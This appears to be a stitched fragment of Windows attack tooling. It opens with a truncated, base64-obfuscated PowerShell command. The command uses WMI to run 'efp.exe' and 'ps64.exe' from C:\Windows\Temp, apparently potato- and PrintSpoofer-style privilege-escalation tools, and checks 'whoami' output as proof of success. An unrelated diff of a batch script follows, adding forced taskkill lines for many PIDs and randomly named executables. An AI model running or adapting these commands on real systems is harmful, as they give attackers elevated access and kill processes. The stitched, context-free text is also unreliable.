 powershell -nop -EncodedCommand UgBlAG0AbwB2AGUALQBJAHQAZQBtACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAnAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAYQBfAHAAZgBfAGUAZgBwAC4AdAB4AHQAJwAgAC0ARgBvAHIAYwBlACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlADsAUgBlAG0AbwB2AGUALQBJAHQAZQBtACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAnAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAYQBfAHAAZgBfAHAAcwAuAHQAeAB0ACcAIAAtAEYAbwByAGMAZQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQA7AHQAcgB5AHsAJAByADAAPQAoAFsAdwBtAGkAYwBsAGEAcwBzAF0AJwBXAGkAbgAzADIAXwBQAHIAbwBjAGUAcwBzACcAKQAuAEMAcgBlAGEAdABlACgAJwAiAEMAOgBcAFcAaQBuAGQAbwB3AHMAXABUAGUAbQBwAFwAZQBmAHAALgBlAHgAZQAiACAAIgBjAG0AZAAgAC8AYwAgAGUAYwBoAG8AIABBAE8ASwBfAE0AQQBSAEsAIAA+ACAAIgBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAXwBwAGYAXwBlAGYAcAAuAHQAeAB0ACIAIAAmACAAdwBoAG8AYQBtAGkAIAAvAHUAcwBlAHIAIAA+AD4AIAAiAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAYQBfAHAAZgBfAGUAZgBwAC4AdAB4AHQAIgAiACAAZQBmAHMAcgBwAGMAJwApADsAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAUgBDADAAPQAnACsAJAByADAALgBSAGUAdAB1AHIAbgBWAGEAbAB1AGUAKQB9AGMAYQB0AGMAaAB7AFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAEUAWAAwAD0AJwArACQAXwAuAEUAeABjAGUAcAB0AGkAbwBuAC4ATQBlAHMAcwBhAGcAZQApAH0AOwB0AHIAeQB7ACQAcgAxAD0AKABbAHcAbQBpAGMAbABhAHMAcwBdACcAVwBpAG4AMwAyAF8AUAByAG8AYwBlAHMAcwAnACkALgBDAHIAZQBhAHQAZQAoACcAIgBDADoAXABXAGkAbgBkAG8AdwBzAFwAVABlAG0AcABcAHAAcwA2ADQALgBlAHgAZQAiACAALQBjACAAIgBjAG0AZAAgAC8AYwAgAGUAYwBoAG8AIABBAE8ASwBfAE0AQQBSAEsAIAA+ACAAIgBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAXwBwAGYAXwBwAHMALgB0AHgAdAAiACAAJgAgAHcAaABvAGEAbQBpACAALwB1AHMAZQByACAAPgA+ACAAIgBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAXwBwAGYAXwBwAHMALgB0AHgAdAAiACIAJwApADsAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAUgBDADEAPQAnACsAJAByADEALgBSAGUAdAB1AHIAbgBWAGEAbAB1AGUAKQB9AGMAYQB0AGMAaAB7AFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAEUAWAAxAD0AJwArACQAXwAuAEUAeABjAGUAcAB0AGkAbwBuAC4ATQBlAHMAcwBhAGcAZQApAH0AOwBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAtAE0AaQBsAGwAaQBzAGUAYwBvAG4AZABzACAANQAwADAAMAA7AGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAnAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAYQBfAHAAZgBfAGUAZgBwAC4AdAB4AHQAJwApAHsAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAFAAUgBPAE8ARgBfAGUAZgBwADoAJwA7AEcAZQB0AC0AQwBvAG4AdABlAG4AdAAgAC0ATABpAHQAZQByAGEAbABQAGEAdABoACAAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAXwBwAGYAXwBlAGYAcAAuAHQAeAB0ACcAfQBlAGwAcwBlAHsAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAE4ATwBQAFIATwBPAEYAXwBlAGYAcAAnAH0AOwBpAGYAKABUAGUAcwB0AC0AUABhAHQAaAAgAC0ATABpAHQAZQByAGEAbABQAGEAdABoACAAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAXwBwAGYAXwBwAHMALgB0AHgAdAAnACkAewBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACcAUABS
@@ -13099,6 +13113,7 @@ taskkill /F /PID 10888 /PID 11536 >nul 2>&1
 taskkill /F /PID 10904 >nul 2>&1
 taskkill /F /PID 10920 >nul 2>&1
 taskkill /F /PID 10948 >nul 2>&1
+taskkill /F /PID 10956 >nul 2>&1
 taskkill /F /PID 11028 >nul 2>&1
 taskkill /F /PID 11064 >nul 2>&1
 taskkill /F /PID 11080 >nul 2>&1
@@ -13220,6 +13235,7 @@ taskkill /F /PID 5436 >nul 2>&1
 taskkill /F /PID 5444 /PID 11956 >nul 2>&1
 taskkill /F /PID 5444 >nul 2>&1
 taskkill /F /PID 5464 >nul 2>&1
+taskkill /F /PID 5484 >nul 2>&1
 taskkill /F /PID 5516 >nul 2>&1
 taskkill /F /PID 5548 >nul 2>&1
 taskkill /F /PID 5572 >nul 2>&1
@@ -13242,6 +13258,7 @@ taskkill /F /PID 5952 >nul 2>&1
 taskkill /F /PID 5964 /PID 12272 >nul 2>&1
 taskkill /F /PID 5972 >nul 2>&1
 taskkill /F /PID 5980 /PID 9680 >nul 2>&1
+taskkill /F /PID 5988 >nul 2>&1
 taskkill /F /PID 6024 >nul 2>&1
 taskkill /F /PID 6048 /PID 12272 >nul 2>&1
 taskkill /F /PID 6100 >nul 2>&1
@@ -13305,10 +13322,12 @@ taskkill /F /PID 7304 >nul 2>&1
 taskkill /F /PID 7312 >nul 2>&1
 taskkill /F /PID 7316 >nul 2>&1
 taskkill /F /PID 7320 >nul 2>&1
+taskkill /F /PID 7372 >nul 2>&1
 taskkill /F /PID 7384 /PID 11600 >nul 2>&1
 taskkill /F /PID 7384 >nul 2>&1
 taskkill /F /PID 7484 >nul 2>&1
 taskkill /F /PID 7488 /PID 9700 >nul 2>&1
+taskkill /F /PID 7492 /PID 10684 >nul 2>&1
 taskkill /F /PID 7508 >nul 2>&1
 taskkill /F /PID 7536 >nul 2>&1
 taskkill /F /PID 7560 /PID 9648 >nul 2>&1
@@ -13317,6 +13336,7 @@ taskkill /F /PID 7596 >nul 2>&1
 taskkill /F /PID 7624 >nul 2>&1
 taskkill /F /PID 7688 >nul 2>&1
 taskkill /F /PID 7716 >nul 2>&1
+taskkill /F /PID 7744 >nul 2>&1
 taskkill /F /PID 7772 >nul 2>&1
 taskkill /F /PID 7808 >nul 2>&1
 taskkill /F /PID 7820 >nul 2>&1
@@ -13443,7 +13463,6 @@ taskkill /f /im w0c18c.exe >nul 2>&1
 taskkill /f /im w0cc4c.exe >nul 2>&1
 taskkill /f /im w0ccb4.exe >nul 2>&1
 taskkill /f /im w0edba.exe >nul 2>&1
-taskkill /f /im w10f4b.exe >nul 2>&1
 taskkill /f /im w11b87.exe >nul 2>&1
 taskkill /f /im w130bb.exe >nul 2>&1
 taskkill /f /im w13901.exe >nul 2>&1
@@ -13476,6 +13495,7 @@ taskkill /f /im w2b3fc.exe >nul 2>&1
 taskkill /f /im w2c13d.exe >nul 2>&1
 taskkill /f /im w2c3f1.exe >nul 2>&1
 taskkill /f /im w2dcb6.exe >nul 2>&1
+taskkill /f /im w2ead2.exe >nul 2>&1
 taskkill /f /im w2f9dd.exe >nul 2>&1
 taskkill /f /im w32f66.exe >nul 2>&1
 taskkill /f /im w350f8.exe >nul 2>&1
@@ -13503,7 +13523,6 @@ taskkill /f /im w46eb1.exe >nul 2>&1
 taskkill /f /im w47dd1.exe >nul 2>&1
 taskkill /f /im w47f8c.exe >nul 2>&1
 taskkill /f /im w4944d.exe >nul 2>&1
-taskkill /f /im w49779.exe >nul 2>&1
 taskkill /f /im w4b215.exe >nul 2>&1
 taskkill /f /im w4b2da.exe >nul 2>&1
 taskkill /f /im w4befb.exe >nul 2>&1
@@ -13555,10 +13574,12 @@ taskkill /f /im w7c77d.exe >nul 2>&1
 taskkill /f /im w7cd1f.exe >nul 2>&1
 taskkill /f /im w7d249.exe >nul 2>&1
 taskkill /f /im w7d585.exe >nul 2>&1
+taskkill /f /im w7da96.exe >nul 2>&1
 taskkill /f /im w7eddc.exe >nul 2>&1
 taskkill /f /im w7f245.exe >nul 2>&1
 taskkill /f /im w828ae.exe >nul 2>&1
 taskkill /f /im w82f51.exe >nul 2>&1
+taskkill /f /im w86e1b.exe >nul 2>&1
 taskkill /f /im w8849a.exe >nul 2>&1
 taskkill /f /im w89af4.exe >nul 2>&1
 taskkill /f /im w8a307.exe >nul 2>&1
@@ -13576,6 +13597,7 @@ taskkill /f /im w9769b.exe >nul 2>&1
 taskkill /f /im w99373.exe >nul 2>&1
 taskkill /f /im w9974b.exe >nul 2>&1
 taskkill /f /im w9d8fd.exe >nul 2>&1
+taskkill /f /im w9e65c.exe >nul 2>&1
 taskkill /f /im w9e7c6.exe >nul 2>&1
 taskkill /f /im w9ead0.exe >nul 2>&1
 taskkill /f /im w9f05b.exe >nul 2>&1
@@ -13612,6 +13634,7 @@ taskkill /f /im wc1bda.exe >nul 2>&1
 taskkill /f /im wc1d7a.exe >nul 2>&1
 taskkill /f /im wc2159.exe >nul 2>&1
 taskkill /f /im wc21e6.exe >nul 2>&1
+taskkill /f /im wc2a9b.exe >nul 2>&1
 taskkill /f /im wc34f7.exe >nul 2>&1
 taskkill /f /im wc377c.exe >nul 2>&1
 taskkill /f /im wc5611.exe >nul 2>&1
@@ -13635,6 +13658,7 @@ taskkill /f /im wd3d18.exe >nul 2>&1
 taskkill /f /im wd5289.exe >nul 2>&1
 taskkill /f /im wd5a33.exe >nul 2>&1
 taskkill /f /im wd613e.exe >nul 2>&1
+taskkill /f /im wd7510.exe >nul 2>&1
 taskkill /f /im wd7b2e.exe >nul 2>&1
 taskkill /f /im wd940d.exe >nul 2>&1
 taskkill /f /im wdaf0d.exe >nul 2>&1
@@ -13644,6 +13668,7 @@ taskkill /f /im wdef28.exe >nul 2>&1
 taskkill /f /im we0fed.exe >nul 2>&1
 taskkill /f /im we31a5.exe >nul 2>&1
 taskkill /f /im we772e.exe >nul 2>&1
+taskkill /f /im we7f33.exe >nul 2>&1
 taskkill /f /im we7f3f.exe >nul 2>&1
 taskkill /f /im wef03f.exe >nul 2>&1
 taskkill /f /im wf351f.exe >nul 2>&1
